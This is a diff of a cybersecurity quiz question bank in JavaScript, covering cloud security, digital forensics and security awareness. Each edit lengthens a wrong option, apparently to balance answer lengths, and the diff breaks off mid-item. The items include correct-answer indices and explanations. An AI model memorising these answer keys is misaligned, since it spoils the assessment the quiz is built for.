@@ -8023,7 +8026,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1093, rank: 1, role: "cloud-security", topic: "CloudTrail Gap Exhibit", difficulty: "INTERMEDIATE",
     exhibit: "Trail: main-trail  Multi-region: NO  Home region: eu-west-1\nLog file validation: ON  Encryption: ON\nData events: OFF  Delivery bucket: audit-logs-prod (same account)",
     q: "What does this audit log configuration show?",
-    options: ["Logging is disabled in some regions leaving blind spots","All regions are logged to a protected account","Management events are recorded","Logs are encrypted and validated"],
+    options: ["Logging is disabled in some regions leaving blind spots","All regions are logged to a protected central audit account","Management events are recorded","Logs are encrypted and validated"],
     correct: 0, why: "Single-region logging misses activity elsewhere.",
     hint: "Regions."
   },
@@ -8059,7 +8062,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1098, rank: 1, role: "cloud-security", topic: "Endpoint and Malware", difficulty: "INTERMEDIATE",
     exhibit: "App subnet 10.1.2.0/24 -> VPC endpoint (vpce-0a12) -> Storage service\nRoute: no NAT, no internet gateway\nBucket policy: aws:SourceVpce = vpce-0a12",
     q: "Which design does this diagram summary describe?",
-    options: ["Storage is open to all users","Traffic to storage goes over the public internet","Traffic to the storage service stays on the private network","Storage has no access controls"],
+    options: ["Storage is open to all users","Traffic to storage goes over the public internet without encryption","Traffic to the storage service stays on the private network","Storage has no access controls"],
     correct: 2, why: "A private endpoint keeps access off the internet.",
     hint: "Endpoint type."
   },
@@ -8271,7 +8274,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1127, rank: 2, role: "cloud-security", topic: "Overly Broad Network Rule", difficulty: "ADVANCED",
     q: "Which rule most clearly violates least privilege?",
-    options: ["Allow 443 from the load balancer to the app tier","Allow all protocols from 0.0.0.0/0 to the database subnet","Allow DNS to the resolver","Allow 5432 from the app tier to the database"],
+    options: ["Allow 443 from the load balancer to the app tier on every host","Allow all protocols from 0.0.0.0/0 to the database subnet","Allow DNS to the resolver","Allow 5432 from the app tier to the database"],
     correct: 1, why: "Exposing everything from anywhere to the database is unrestricted exposure.",
     hint: "All from anywhere."
   },
@@ -8491,7 +8494,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1157, rank: 3, role: "cloud-security", topic: "Network Policy Exhibit", difficulty: "EXPERT",
     exhibit: "kind: NetworkPolicy\nmetadata: name=payments-ingress namespace=payments\nspec:\n  podSelector: {}\n  policyTypes: [Ingress]\n  ingress:\n  - from: [{podSelector: {matchLabels: {tier: web}}}]",
     q: "What is the effect of this Kubernetes network policy?",
-    options: ["All pods in the cluster accept traffic from anywhere","Pods in other namespaces may reach the payments pods freely","The web tier cannot send any traffic at all","Pods in the payments namespace accept traffic only from the web tier"],
+    options: ["All pods in the cluster accept traffic from anywhere","Pods in other namespaces may reach the payments pods freely on any port","The web tier cannot send any traffic at all","Pods in the payments namespace accept traffic only from the web tier"],
     correct: 3, why: "Ingress rules limit allowed sources to the labelled web tier.",
     hint: "Ingress from podSelector."
   },
@@ -8535,7 +8538,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1163, rank: 3, role: "cloud-security", topic: "Data Protection Design", difficulty: "EXPERT",
     exhibit: "DATA STATES\nat rest: encrypted\nin transit: TLS\nin use: plaintext in memory on shared host",
     q: "This workload processes decrypted patient data in memory. What would add protection while it runs?",
-    options: ["Disk encryption only, since the data is already encrypted when stored","More detailed logging of each process that reads the patient records","Confidential computing using a hardware-based trusted execution environment","A larger instance so data can be processed faster and leave memory sooner"],
+    options: ["Disk encryption only, since the data is already encrypted when stored","More detailed logging of each process that reads the patient records","Confidential computing using a hardware-based trusted execution environment","A larger instance so data can be processed faster and leave memory a little sooner"],
     correct: 2, why: "Disk and transport encryption do not cover data in memory. Confidential computing uses a hardware trusted execution environment to protect data in use.",
     hint: "Memory protection."
   },
@@ -9031,7 +9034,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1230, rank: 4, role: "cloud-security", topic: "Storage Policy Exhibit", difficulty: "EXPERT",
     exhibit: "{\"Effect\":\"Allow\",\"Principal\":\"*\",\"Action\":\"s3:GetObject\",\"Resource\":\"arn:aws:s3:::company-reports/*\"}\nBlockPublicAccess: off",
     q: "What is the effect of this bucket policy?",
-    options: ["Anyone on the internet can read every object","Objects are encrypted with a customer key","Only the account owner can read objects","Only listed roles can read objects"],
+    options: ["Anyone on the internet can read every object","Objects are encrypted with a customer-managed key","Only the account owner can read objects","Only listed roles can read objects"],
     correct: 0, why: "A wildcard principal with GetObject opens the bucket to everyone.",
     hint: "Principal: *."
   },
@@ -9039,7 +9042,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1231, rank: 4, role: "cloud-security", topic: "Cloud Coverage Review", difficulty: "EXPERT",
     exhibit: "CLOUD TECHNIQUES: 62\nmapped detections: 21\ntested: 6",
     q: "A coverage table is shown. Which approach best finds gaps in cloud detection coverage?",
-    options: ["Ask the cloud provider which threats its native tools detect by default","Map the cloud attack techniques to existing detections and test what actually fires","Count the alerts raised each month and compare with the previous year","Count the dashboards built for cloud services and their coverage of accounts"],
+    options: ["Ask the cloud provider which threats its native tools detect by default","Map the cloud attack techniques to existing detections and test what actually fires","Count the alerts raised each month and compare with the previous year","Count the dashboards built for cloud services and their coverage of accounts and regions"],
     correct: 1, why: "Only 21 of 62 techniques are mapped and 6 tested. Mapping techniques to detections and testing what fires finds the real gaps; alert or dashboard counts do not.",
     hint: "Map and test."
   },
@@ -9186,7 +9189,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1251, rank: 0, role: "digital-forensics", topic: "Purpose of Digital Forensics", difficulty: "BEGINNER",
     q: "What is the main purpose of digital forensics?",
-    options: ["To replace the need for any incident response plan","To identify collect and analyse digital evidence properly","To remove all traces of an incident from the systems","To decide which staff members should be dismissed"],
+    options: ["To replace the need for any incident response plan","To identify collect and analyse digital evidence properly","To remove all traces of an incident from the affected systems","To decide which staff members should be dismissed"],
     correct: 1, why: "Forensics recovers and interprets evidence in a way that others can verify.",
     hint: "Evidence handling."
   },
@@ -9221,14 +9224,14 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1256, rank: 0, role: "digital-forensics", topic: "First Responder Action", difficulty: "BEGINNER",
     q: "A suspect laptop is found switched on and unlocked. What is the BEST first action for the first responder?",
-    options: ["Browse the files to see what the user was doing","Close all open programs, and shut the laptop down at once","Photograph the screen and record what is running before any change","Plug in a USB drive and copy the documents folder"],
+    options: ["Browse the files to see what the user was doing","Close all open programs, and shut the laptop down at once to protect it","Photograph the screen and record what is running before any change","Plug in a USB drive and copy the documents folder"],
     correct: 2, why: "Shutting down at once is the runner-up as it feels safe, but it destroys volatile data that may be the only copy of key evidence.",
     hint: "Document before touching."
   },
   {
     id: 1257, rank: 0, role: "digital-forensics", topic: "Evidence Bag Labelling", difficulty: "BEGINNER",
     q: "What information should an evidence label carry?",
-    options: ["Only the brand name of the device inside the bag","The personal opinion of the collector about the case","Only the price of the device when it was bought","Item number description date time and the name of the collector"],
+    options: ["Only the brand name of the device inside the bag","The personal opinion of the collector about the case and the suspect","Only the price of the device when it was bought","Item number description date time and the name of the collector"],
     correct: 3, why: "Clear labelling lets anyone identify and track the item.",
     hint: "Identify the item."
   },
@@ -9242,7 +9245,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1259, rank: 0, role: "digital-forensics", topic: "Deleted File Behaviour", difficulty: "BEGINNER",
     q: "What usually happens when a file is deleted in a normal way?",
-    options: ["The data is erased from the disk at that moment","The data is encrypted using the user's password","The data is moved to a secret folder on the network","The space is marked as free but the data often remains"],
+    options: ["The data is erased from the disk at that moment","The data is encrypted using the user's password","The data is moved to a secret folder on the network share","The space is marked as free but the data often remains"],
     correct: 3, why: "The data stays until it is overwritten which makes recovery possible.",
     hint: "Marked not erased."
   },
@@ -9278,7 +9281,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1264, rank: 0, role: "digital-forensics", topic: "Metadata Meaning", difficulty: "BEGINNER",
     q: "What is metadata in a digital file?",
-    options: ["The main text that is visible on the page","The icon that is shown on the desktop","The password that protects the file","Data about the file such as author dates and device"],
+    options: ["The main text that is visible on the page when it is opened","The icon that is shown on the desktop","The password that protects the file","Data about the file such as author dates and device"],
     correct: 3, why: "Metadata can show how and when a file was created or changed.",
     hint: "Data about data."
   },
@@ -9286,7 +9289,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1265, rank: 0, role: "digital-forensics", topic: "Email Header Exhibit", difficulty: "BEGINNER",
     exhibit: "Received: from mail.example.net (203.0.113.8) by mx1.corp.example with SMTP; Mon, 03 Nov 2025 09:12:40 +0000\nReceived: from [10.4.4.19] by mail.example.net; Mon, 03 Nov 2025 09:12:36 +0000\nFrom: Alex <alex@example.net>\nSubject: Invoice",
     q: "Which part of this header most helps trace the route of the message?",
-    options: ["The font used in the body of the message","The Subject line chosen by the sender","The Received lines showing each server that handled it","The signature block at the end of the message"],
+    options: ["The font used in the body of the message","The Subject line chosen by the sender","The Received lines showing each server that handled it","The signature block at the end of the message from the sender"],
     correct: 2, why: "Received lines record the servers the message passed through.",
     hint: "Follow the servers."
   },
@@ -9300,14 +9303,14 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1267, rank: 0, role: "digital-forensics", topic: "Evidence Storage", difficulty: "BEGINNER",
     q: "How should seized devices be stored before examination?",
-    options: ["In an open drawer in a shared office","With the suspect and they can keep them safe","In a car for convenience until needed","In a secure location with access limited, and recorded"],
+    options: ["In an open drawer in a shared office","With the suspect, as they can keep them safe until they are needed","In a car for convenience until needed","In a secure location with access limited, and recorded"],
     correct: 3, why: "Controlled storage maintains integrity and custody.",
     hint: "Secure and logged."
   },
   {
     id: 1268, rank: 0, role: "digital-forensics", topic: "Photographing the Scene", difficulty: "BEGINNER",
     q: "Why photograph a device and its connections before moving it?",
-    options: ["To record its original state and layout","To share pictures with the press","To make the case file look larger","To avoid labelling the cables"],
+    options: ["To record its original state and layout","To share pictures with the press","To make the case file look larger and more complete","To avoid labelling the cables"],
     correct: 0, why: "Photographing the device and connections records the scene as found, which supports later reconstruction and shows nothing was altered.",
     hint: "Record as found."
   },
@@ -9321,7 +9324,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1270, rank: 0, role: "digital-forensics", topic: "Browser History Value", difficulty: "BEGINNER",
     q: "What can browser history help an investigator understand?",
-    options: ["The model of the router","The speed of the internet connection","The password of the user for each site","Which sites were visited and roughly when"],
+    options: ["The model of the router","The speed of the internet connection","The password of the user for each site visited","Which sites were visited and roughly when"],
     correct: 3, why: "Browsing records show user activity over time.",
     hint: "Sites and times."
   },
@@ -9407,7 +9410,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1282, rank: 0, role: "digital-forensics", topic: "Live vs Dead Acquisition", difficulty: "BEGINNER",
     q: "What is a dead acquisition?",
-    options: ["Imaging memory of a running system","Imaging a drive from a powered-off system","Copying files over email","Taking photos of the screen"],
+    options: ["Imaging the memory of a running system while it is live","Imaging a drive from a powered-off system","Copying files over email","Taking photos of the screen"],
     correct: 1, why: "Dead acquisition avoids running the suspect system.",
     hint: "Powered off."
   },
@@ -9442,7 +9445,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1287, rank: 0, role: "digital-forensics", topic: "Photograph of Serial Numbers", difficulty: "BEGINNER",
     q: "Why record serial numbers of seized devices?",
-    options: ["To identify each item uniquely","To impress the court","To make the label colourful","To avoid hashing"],
+    options: ["To identify each item uniquely","To impress the court","To make each evidence label colourful","To avoid hashing"],
     correct: 0, why: "Unique identifiers prevent confusion between similar items.",
     hint: "Unique id."
   },
@@ -9479,7 +9482,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1292, rank: 0, role: "digital-forensics", topic: "Handling of Original Media", difficulty: "BEGINNER",
     q: "Where should original media be kept once imaged?",
-    options: ["On the examiner's desk for convenience","In the suspect's bag","In the recycling","In secure storage with the custody record updated"],
+    options: ["On the examiner's desk for convenience during the case","In the suspect's bag","In the recycling","In secure storage with the custody record updated"],
     correct: 3, why: "Originals may be needed again by the court.",
     hint: "Protect it and keep the record current."
   },
@@ -9493,7 +9496,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1294, rank: 0, role: "digital-forensics", topic: "Screenshots as Evidence", difficulty: "BEGINNER",
     q: "What is a limitation of using screenshots alone as evidence?",
-    options: ["They are always more reliable than source data","They contain the full disk contents","They cannot be printed","They can be edited, and lack underlying metadata"],
+    options: ["They are always more reliable than the source data","They contain the full disk contents","They cannot be printed","They can be edited, and lack underlying metadata"],
     correct: 3, why: "Source artefacts are stronger than images of them.",
     hint: "Easy to alter."
   },
@@ -9521,7 +9524,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1298, rank: 0, role: "digital-forensics", topic: "Slack Space Meaning", difficulty: "BEGINNER",
     q: "What is slack space on a drive?",
-    options: ["A list of the programs that start with the system","A folder that holds the user's desktop items","Unused space at the end of a file's last allocated block","A special area for the passwords of the users"],
+    options: ["A list of the programs that start with the system at boot time","A folder that holds the user's desktop items","Unused space at the end of a file's last allocated block","A special area for the passwords of the users"],
     correct: 2, why: "Slack space can hold remnants of earlier data.",
     hint: "Leftover space."
   },
@@ -9798,7 +9801,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1337, rank: 1, role: "digital-forensics", topic: "Deleted Partition Recovery", difficulty: "INTERMEDIATE",
     q: "What may help recover a deleted partition?",
-    options: ["Formatting the drive again","Scanning the disk for file system signatures","Running a defragmentation","Installing a new operating system on it"],
+    options: ["Formatting the drive again","Scanning the disk for file system signatures","Running a defragmentation","Installing a new operating system on it straight away"],
     correct: 1, why: "Signature scanning can find lost structures.",
     hint: "Scan for signatures."
   },
@@ -9863,7 +9866,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1346, rank: 1, role: "digital-forensics", topic: "Hibernation File Value", difficulty: "INTERMEDIATE",
     q: "Why can a hibernation file be valuable?",
-    options: ["It contains the full history of the internet","It holds a snapshot of memory from the time of hibernation","It is created only when a virus is present","It stores the passwords of every user in clear text"],
+    options: ["It contains the full history of the internet","It holds a snapshot of memory from the time of hibernation","It is created only when a virus is present","It stores the passwords of every user in clear text for recovery"],
     correct: 1, why: "The file preserves the system state in memory.",
     hint: "Memory snapshot."
   },
@@ -10019,7 +10022,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1368, rank: 2, role: "digital-forensics", topic: "Report Review Exhibit", difficulty: "ADVANCED",
     exhibit: "Finding 4: The user deleted the project files on 2025-10-11 to hide them.\nSupporting exhibit: (none cited)\nMethod: (not stated)\nReviewer: -",
     q: "What is wrong with this report finding?",
-    options: ["It states a conclusion without citing the supporting evidence","It was reviewed by a second examiner before it was issued","It cites the exhibit number and the hash value of the image","It explains the method used and its known limits"],
+    options: ["It states a conclusion without citing the supporting evidence","It was reviewed by a second examiner before it was issued","It cites the exhibit number and the hash value of the image it used","It explains the method used and its known limits"],
     correct: 0, why: "Finding 4 states the user deleted the files to hide them, but cites no exhibit, method or reviewer. Conclusions in a report must be traceable to supporting evidence.",
     hint: "Where is the evidence?"
   },
@@ -10054,14 +10057,14 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1373, rank: 2, role: "digital-forensics", topic: "Cloud Storage Logs", difficulty: "ADVANCED",
     q: "What do cloud storage access logs show?",
-    options: ["The provider's internal design documents","Who accessed which object, from where, and when","Staff salary amounts","The laptop model at the owner's home"],
+    options: ["The provider's internal design documents for the service","Who accessed which object, from where, and when","Staff salary amounts","The laptop model at the owner's home"],
     correct: 1, why: "Cloud storage access logs show who accessed which object, from where and when, giving an access trail.",
     hint: "Who and when."
   },
   {
     id: 1374, rank: 2, role: "digital-forensics", topic: "File Signature Analysis", difficulty: "ADVANCED",
     q: "Why compare a file's signature with its extension?",
-    options: ["To rename the files to a new standard","To delete files that are old","To increase the file size on the disk","To find files whose type was disguised"],
+    options: ["To rename the files to a new naming standard","To delete files that are old","To increase the file size on the disk","To find files whose type was disguised"],
     correct: 3, why: "A file signature that does not match the extension suggests the file type was disguised, for example an executable renamed as an image.",
     hint: "Signature mismatch."
   },
@@ -10716,7 +10719,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1464, rank: 4, role: "digital-forensics", topic: "Evidence Integrity Review", difficulty: "EXPERT",
     exhibit: "EVIDENCE LOG\nitem 14: image.dd\nhash: MD5 only (d41d8cd98f00b204e9800998ecf8427e)",
     q: "The evidence set uses the hash below. Why is this a concern for evidence integrity?",
-    options: ["The value is the MD5 of empty input and MD5 alone is collision-prone, so it cannot vouch for the image","MD5 cannot detect any change to a file, so recording a hash adds nothing to the evidence log","The value proves the image is intact, but MD5 is slow and delays imaging of large drives","One hash is enough here; the real concern is that the acquisition time is missing from the log"],
+    options: ["The value is the MD5 of empty input and MD5 alone is collision-prone, so it cannot vouch for the image","MD5 cannot detect any change to a file, so recording a hash adds nothing to the evidence log","The value proves the image is intact, but MD5 is slow and delays imaging of large drives","One hash is enough here; the real concern is that the acquisition time is missing from the evidence log"],
     correct: 0, why: "MD5 has known collisions and the logged value is the MD5 of an empty input, so it cannot support a claim that the image is unchanged. Use a stronger algorithm such as SHA-256.",
     hint: "Weak hash."
   },
@@ -10972,7 +10975,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1499, rank: 4, role: "digital-forensics", topic: "Reconstruction Review", difficulty: "EXPERT",
     exhibit: "TIMELINE\n10:02 login (auth log)\n10:03 file open (laptop)\n10:05 upload (proxy)\nsources agree within 2 s",
     q: "A reconstruction exhibit is shown. What makes a reconstruction of events convincing in court?",
-    options: ["The seniority and reputation of the examiner presenting the evidence","A confident, well-rehearsed presentation of the timeline in court","Corroboration from independent sources with documented methods and clear limits","A single detailed log line that shows the key event clearly"],
+    options: ["The seniority and reputation of the examiner presenting the evidence and the years of service","A confident, well-rehearsed presentation of the timeline in court","Corroboration from independent sources with documented methods and clear limits","A single detailed log line that shows the key event clearly"],
     correct: 2, why: "Independent sources (auth log, laptop, proxy) agree within 2 seconds, so the reconstruction is corroborated. Courts value corroboration, documented methods and stated limits over confidence or seniority.",
     hint: "Several sources telling the same story."
   },
@@ -11014,7 +11017,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1505, rank: 0, role: "generalist", topic: "Endpoint and Malware", difficulty: "BEGINNER",
     q: "Which action best protects sensitive data stored on a laptop if it is lost or stolen?",
-    options: ["Turn on full-disk encryption before the laptop leaves the office","Give every colleague an administrator account on the laptop","Save passwords in a plain-text file on the desktop","Disable the screen lock to make access quicker"],
+    options: ["Turn on full-disk encryption before the laptop leaves the office","Give every colleague an administrator account on the laptop as a backup","Save passwords in a plain-text file on the desktop","Disable the screen lock to make access quicker"],
     correct: 0, why: "Full-disk encryption helps protect stored data against unauthorised access if a device is lost or stolen.",
     hint: "Consider which control protects the data itself, not just access to the desktop."
   },
@@ -11061,7 +11064,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1511, rank: 0, role: "generalist", topic: "Safe Browsing", difficulty: "BEGINNER",
     q: "What should you do if a website unexpectedly asks you to download a browser update?",
-    options: ["Download the update immediately because the pop-up says it is urgent","Disable browser protections so the update can install","Install the first update link found in a search advert","Close the pop-up and update through the browser's own official settings"],
+    options: ["Download the update immediately because the pop-up says it is urgent and critical","Disable browser protections so the update can install","Install the first update link found in a search advert","Close the pop-up and update through the browser's own official settings"],
     correct: 3, why: "Unexpected update pop-ups can be malicious. Use the browser's built-in update mechanism or its official website.",
     hint: "Use the browser's own update settings."
   },
@@ -11075,7 +11078,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1513, rank: 0, role: "generalist", topic: "Backup Basics", difficulty: "BEGINNER",
     q: "Why are backups important?",
-    options: ["They guarantee that malware can never run on the device","They replace the need to install security updates","They help restore data after loss, damage or ransomware","They make passwords unnecessary for backed-up accounts"],
+    options: ["They guarantee that malware can never run on the device again","They replace the need to install security updates","They help restore data after loss, damage or ransomware","They make passwords unnecessary for backed-up accounts"],
     correct: 2, why: "Recoverable backups reduce the impact of accidental deletion, device failure and some cyber incidents.",
     hint: "Think about recovering files after they are lost."
   },
@@ -11089,7 +11092,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1515, rank: 0, role: "generalist", topic: "Privacy and Data Protection", difficulty: "BEGINNER",
     q: "You receive a file containing personal data that you do not need. What should you do?",
-    options: ["Copy it to your personal email account so that you can find it later","Store extra copies on shared drives just in case","Share it in the team chat so others can decide","Follow your organisation's data-handling and deletion rules for personal data"],
+    options: ["Copy it to your personal email account so that you can find it later if it is needed","Store extra copies on shared drives just in case","Share it in the team chat so others can decide","Follow your organisation's data-handling and deletion rules for personal data"],
     correct: 3, why: "Personal data should be handled only for legitimate purposes and retained according to policy.",
     hint: "Avoid keeping or sharing data without a need."
   },
@@ -11159,7 +11162,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1525, rank: 0, role: "generalist", topic: "Password Managers", difficulty: "BEGINNER",
     q: "What is a key benefit of a reputable password manager?",
-    options: ["It makes every account share one convenient password","It prevents every form of account compromise or phishing","It generates and securely stores unique passwords for you","It means MFA is no longer useful on any account"],
+    options: ["It makes every account share one convenient password","It prevents every form of account compromise or phishing attack","It generates and securely stores unique passwords for you","It means MFA is no longer useful on any account"],
     correct: 2, why: "Password managers help users maintain unique, strong passwords without memorising each one.",
     hint: "Focus on unique credentials and secure storage."
   },
@@ -11173,7 +11176,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1527, rank: 1, role: "generalist", topic: "DMARC", difficulty: "INTERMEDIATE",
     q: "What is a principal purpose of DMARC?",
-    options: ["Setting a policy and reporting framework based on SPF and DKIM results","Encrypting all email content between mail servers","Blocking every inbound message that contains a link or an attachment","Replacing DNS records with a mail-specific directory"],
+    options: ["Setting a policy and reporting framework based on SPF and DKIM results","Encrypting all email content between mail servers","Blocking every inbound message that contains a link or an attachment from outside","Replacing DNS records with a mail-specific directory"],
     correct: 0, why: "DMARC lets domain owners specify handling for messages that fail alignment checks and receive reports.",
     hint: "It builds on existing email authentication mechanisms."
   },
@@ -11236,7 +11239,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1536, rank: 1, role: "generalist", topic: "Password Storage Choice", difficulty: "INTERMEDIATE",
     q: "Why are passwords stored as salted hashes rather than encrypted values?",
-    options: ["Hashes can be decrypted by support staff when a user forgets the password","There is no key that, if stolen, would reveal every stored password at once","Encryption is too slow for logins, while hashing has no measurable cost","Hashing makes passwords shorter, so the database needs less storage"],
+    options: ["Hashes can be decrypted by support staff when a user forgets the password to an account","There is no key that, if stolen, would reveal every stored password at once","Encryption is too slow for logins, while hashing has no measurable cost","Hashing makes passwords shorter, so the database needs less storage"],
     correct: 1, why: "Encrypted passwords can all be recovered by anyone who obtains the key; a one-way salted hash has no key to steal, so each password must be guessed.",
     hint: "What would a stolen key give an attacker?"
   },
@@ -11334,7 +11337,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1550, rank: 2, role: "generalist", topic: "Password Hash Tuning", difficulty: "ADVANCED",
     q: "A team uses a slow password-hashing function. How should its work factor be chosen?",
-    options: ["Set it as low as possible so that sign-ins are never delayed","As high as the login service can tolerate, and review it as hardware gets faster","Use the default chosen ten years ago, since work factors never need changing","Make it random for each user so that attackers cannot predict it"],
+    options: ["Set it as low as possible so that sign-ins are never delayed","As high as the login service can tolerate, and review it as hardware gets faster","Use the default chosen ten years ago, since work factors never need changing over time","Make it random for each user so that attackers cannot predict it"],
     correct: 1, why: "The work factor should make each guess as costly as practical without hurting logins, and be raised over time as hardware improves.",
     hint: "Balance cost to attackers against login speed, over time."
   },
@@ -11501,7 +11504,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1573, rank: 3, role: "generalist", topic: "Session Token Security", difficulty: "EXPERT",
     q: "An attacker steals a valid session token after a user has passed MFA. Which design control best limits its reuse?",
-    options: ["Short-lived tokens, device binding and continuous risk evaluation of sessions","Longer session lifetimes so that users are prompted for MFA less often","Requiring the same password at every sign-in","Disabling MFA so that fewer tokens are issued"],
+    options: ["Short-lived tokens, device binding and continuous risk evaluation of sessions","Longer session lifetimes so that users are prompted for MFA less often during the working day","Requiring the same password at every sign-in","Disabling MFA so that fewer tokens are issued"],
     correct: 0, why: "MFA protects the sign-in, not the session that follows, so tokens should be short-lived, bound to the device and re-evaluated as risk changes.",
     hint: "MFA does not help once a valid session already exists."
   },
@@ -11764,7 +11767,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1610, rank: 0, role: "generalist", topic: "Pentesting Ethics", difficulty: "BEGINNER",
     q: "What must a penetration tester have before starting a test?",
-    options: ["Written authorisation from the owner that defines the scope","Verbal approval from any employee who works at the target","A copy of the target's administrator passwords","Nothing, as long as the aim is to help the organisation"],
+    options: ["Written authorisation from the owner that defines the scope","Verbal approval from any employee who works at the target organisation","A copy of the target's administrator passwords","Nothing, as long as the aim is to help the organisation"],
     correct: 0, why: "Testing without clear written permission and scope can be illegal and may cause harm to systems that were never meant to be tested.",
     hint: "Good intentions do not replace permission."
   },
@@ -11991,7 +11994,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1642, rank: 4, role: "generalist", topic: "M&A Due Diligence", difficulty: "EXPERT",
     q: "During due diligence for an acquisition, what is the most appropriate cyber security approach?",
-    options: ["Ignore cyber risk until the acquisition has been completed","Rely solely on the seller's written assurances and warranties","Assess the target's security posture and liabilities before close","Connect the two networks immediately to speed up integration work"],
+    options: ["Ignore cyber risk until the acquisition has been completed","Rely solely on the seller's written assurances and warranties","Assess the target's security posture and liabilities before close","Connect the two networks immediately to speed up the integration work"],
     correct: 2, why: "Acquisitions can import hidden breaches, weak controls and liabilities, so risk should be assessed before close and integration done in a controlled way.",
     hint: "You inherit the target's risks along with its assets."
   },
@@ -12133,7 +12136,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1662, rank: 3, role: "generalist", topic: "Configuration Management", difficulty: "EXPERT",
     exhibit: "COMPLIANCE SCAN\nservers: 2,400\nmatch baseline: 61%\nlast manual review: 14 months ago",
     q: "What approach keeps these systems consistently hardened?",
-    options: ["Manual checklists completed by administrators for each server","Define baselines as code, deploy them automatically and detect drift continuously","Trusting experienced administrators to harden systems as they build them","An annual audit that samples systems against the hardening standard"],
+    options: ["Manual checklists completed by administrators for each server","Define baselines as code, deploy them automatically and detect drift continuously","Trusting experienced administrators to harden systems by hand as they build each one","An annual audit that samples systems against the hardening standard"],
     correct: 1, why: "Only 61% of 2,400 servers match the baseline and the last manual review was 14 months ago. Baselines as code, automatic deployment and continuous drift detection keep systems consistently hardened.",
     hint: "Code and drift."
   },
@@ -12823,7 +12826,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1753, rank: 0, role: "generalist", topic: "Urgent Approval on Public Wi-Fi", difficulty: "BEGINNER",
     q: "You must approve an urgent expense on your phone while at an airport that offers free Wi-Fi. What is the BEST way to proceed?",
-    options: ["Use the airport Wi-Fi because the network name looks official and the page loads quickly","Wait until you are back home to approve it, even though the approval is urgent","Turn off your phone's security settings so that the approval app loads faster","Use your mobile data connection, or the company VPN if you need Wi-Fi, and then approve it"],
+    options: ["Use the airport Wi-Fi because the network name looks official and the page loads very quickly","Wait until you are back home to approve it, even though the approval is urgent","Turn off your phone's security settings so that the approval app loads faster","Use your mobile data connection, or the company VPN if you need Wi-Fi, and then approve it"],
     correct: 3, why: "Waiting is safe but impractical for an urgent approval. Using mobile data or the company VPN lets you act quickly without trusting an unknown network.",
     hint: "Look for a way to be both safe and timely."
   },
@@ -13296,7 +13299,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1816, rank: 0, role: "generalist", topic: "Phone Lock and Remote Wipe", difficulty: "BEGINNER",
     q: "Why should a phone with work email have a screen lock and remote wipe enabled?",
-    options: ["So that apps update automatically","So that data stays protected and can be erased if the phone is lost","So that the phone can be shared securely with colleagues","So that the battery lasts longer"],
+    options: ["So that apps update automatically","So that data stays protected and can be erased if the phone is lost","So that the phone can be shared securely with colleagues when they need to check email","So that the battery lasts longer"],
     correct: 1, why: "A lock prevents casual access and remote wipe lets the organisation erase data if the device is lost or stolen.",
     hint: "Think about the phone being lost on a bus."
   },
@@ -13592,7 +13595,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1858, rank: 0, role: "generalist", topic: "Rootkits", difficulty: "BEGINNER",
     q: "What is a rootkit designed to do?",
-    options: ["Hide malware from the system and tools","Store passwords securely","Speed up the computer's start-up time","Remove viruses automatically"],
+    options: ["Hide malware from the system and tools","Store passwords securely","Speed up the computer's start-up time each day","Remove viruses automatically"],
     correct: 0, why: "Rootkits conceal malicious activity so that it is harder to detect and remove.",
     hint: "Think about concealment."
   },
@@ -13687,7 +13690,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1871, rank: 1, role: "generalist", topic: "EDR Capabilities", difficulty: "INTERMEDIATE",
     q: "What do EDR tools typically add beyond traditional signature-based antivirus?",
-    options: ["Faster scanning of email attachments","A way to remove the need for passwords","Continuous behaviour recording with response tools","Automatic installation of operating system updates"],
+    options: ["Faster scanning of email attachments","A way to remove the need for passwords","Continuous behaviour recording with response tools","Automatic installation of operating system updates each week"],
     correct: 2, why: "EDR records process, network and file activity so analysts can investigate and respond, whereas signature scanning mainly matches known malware.",
     hint: "Think about detection and response, not just blocking."
   },
@@ -13861,7 +13864,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1895, rank: 1, role: "generalist", topic: "Classifying Incident Severity", difficulty: "INTERMEDIATE",
